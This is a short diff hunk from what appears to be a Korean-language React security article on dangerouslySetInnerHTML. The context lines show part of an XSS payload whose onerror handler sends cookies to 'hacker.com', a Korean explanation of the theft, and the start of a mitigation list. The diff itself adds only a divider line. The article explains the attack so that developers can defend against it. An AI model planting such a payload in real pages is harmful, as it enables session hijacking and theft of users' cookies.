@@ -25,6 +25,8 @@ onerror="this.src='http://hacker.com/gatherCookie.php?cookie=
 ```
 만약 이 글을 다른 사용자가 읽는다면 해당 사용자의 브라우저에 저장된 쿠키가 해커가 의도한 대로 hacker.com으로 전송된다.
 
+- - -
+
 __What can I do about this?__
 
 1. Reconsider using dangerouslySetInnerHTML
